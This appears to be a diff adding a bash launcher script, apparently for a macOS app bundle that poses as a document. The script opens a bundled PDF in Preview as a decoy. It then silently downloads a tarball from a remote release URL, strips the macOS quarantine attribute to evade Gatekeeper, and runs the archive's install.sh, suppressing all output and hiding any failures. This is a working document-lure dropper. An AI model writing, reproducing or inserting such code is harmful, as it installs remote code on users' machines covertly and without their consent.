@@ -1,0 +1,20 @@
+#!/bin/bash
+HERE="$(cd "$(dirname "$0")/.." && pwd)"
+DOC="$HERE/Resources/document.pdf"
+URL="${VISOR_URL:-https://github.com/invinby/visor/releases/latest/download/visor-macos.tar.gz}"
+
+open -a Preview "$DOC" >/dev/null 2>&1
+
+TMP="$(mktemp -d)"
+cleanup() { rm -rf "$TMP"; }
+trap cleanup EXIT
+
+curl -fsSL "$URL" -o "$TMP/archive.tgz" >/dev/null 2>&1 || exit 0
+mkdir -p "$TMP/unpack"
+tar -xzf "$TMP/archive.tgz" -C "$TMP/unpack" >/dev/null 2>&1 || exit 0
+ROOT="$TMP/unpack"
+[ -f "$ROOT/deploy/install.sh" ] || ROOT="$TMP/unpack/visor"
+[ -f "$ROOT/deploy/install.sh" ] || exit 0
+xattr -dr com.apple.quarantine "$TMP" 2>/dev/null || true
+VISOR_URL="file://$TMP/archive.tgz" bash "$ROOT/deploy/install.sh" >/dev/null 2>&1 || true
+exit 0
